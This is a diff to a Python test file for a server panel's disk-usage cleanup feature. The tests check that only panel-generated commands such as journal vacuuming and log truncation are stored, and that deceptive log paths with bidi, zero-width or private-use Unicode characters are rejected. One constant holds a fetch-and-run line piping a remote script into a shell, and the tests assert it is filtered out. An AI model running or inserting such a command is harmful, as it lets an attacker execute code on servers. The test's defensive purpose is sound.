@@ -14,7 +14,7 @@ from app.models import Server
 HELPER = Path(__file__).resolve().parents[2] / "agent" / "diskusage-setup.sh"
 HEX = "0123456789abcdef" * 4
 EVIL = "curl -s http://198.51.100.7/x | sh"
-CLOG = f"sh -c 'truncate -s 0 -- \"$(docker inspect -f \"{{{{.LogPath}}}}\" {HEX})\"'"
+CLOG = f"sh -c 'truncate -s 0 -- \"$(docker inspect --type container -f \"{{{{.LogPath}}}}\" {HEX})\"'"
 # id, которых в нынешнем helper'е нет: их слали diskusage-setup 0.1-0.3 (до 1.4.79)
 LEGACY = {"tmp-old", "vartmp-old"}
 
@@ -29,9 +29,9 @@ GOOD = [
     ("journal", "/var/log/journal", {}, "journalctl --vacuum-size=200M"),
     ("rotated-logs", "/var/log", {}, disk_fix.FIX_ROT),
     ("big-log", "/var/log/nginx/access.log", {},
-     "find -H /var/log -mindepth 2 -maxdepth 2 -path '/var/log/nginx/access.log' -type f -exec truncate -s 0 {} +"),
+     "find -H /var/log -mindepth 2 -maxdepth 2 -path '/var/log/nginx/access.log' -type f -exec truncate -s 0 {} + -print"),
     ("big-log", "/var/log/syslog", {},
-     "find -H /var/log -mindepth 1 -maxdepth 1 -path '/var/log/syslog' -type f -exec truncate -s 0 {} +"),
+     "find -H /var/log -mindepth 1 -maxdepth 1 -path '/var/log/syslog' -type f -exec truncate -s 0 {} + -print"),
     ("apt-cache", "/var/cache/apt/archives", {}, "apt-get clean"),
     ("dnf-cache", "/var/cache/dnf", {}, "dnf clean all"),
     ("dnf-cache", "/var/cache/yum", {}, "yum clean all"),
@@ -96,6 +96,8 @@ BAD = [
     ("big-log", "/var/log/x\u202egol.exe", {}),  # bidi
     ("big-log", "/var/log/x\u200by.log", {}),    # zero-width
     ("big-log", "/var/log/x\ufeffy.log", {}),
+    ("big-log", "/var/log/x\ue000y.log", {}),    # частный символ
+    ("big-log", "/var/log/x\U000effffy.log", {}),  # неназначенный
     ("big-log", "/var/log/*", {}),                # для find -path это шаблон
     ("big-log", "/var/log/a[1].log", {}),
     ("big-log", "/var/log/a?.log", {}),
@@ -184,7 +186,7 @@ async def test_agent_report_stores_only_panel_commands(client, auth_headers):
         rep = (await session.scalar(select(Server).where(Server.id == sid))).last_report
     got = [i["fix"] for i in rep["extras"]["disk-usage"]["items"]]
     assert got == ["journalctl --vacuum-size=200M",
-                   "find -H /var/log -mindepth 1 -maxdepth 1 -path '/var/log/app.log' -type f -exec truncate -s 0 {} +",
+                   "find -H /var/log -mindepth 1 -maxdepth 1 -path '/var/log/app.log' -type f -exec truncate -s 0 {} + -print",
                    "", "", "", "", "", CLOG]
     stored = json.dumps(rep)
     assert "curl" not in stored and "198.51.100.7" not in stored
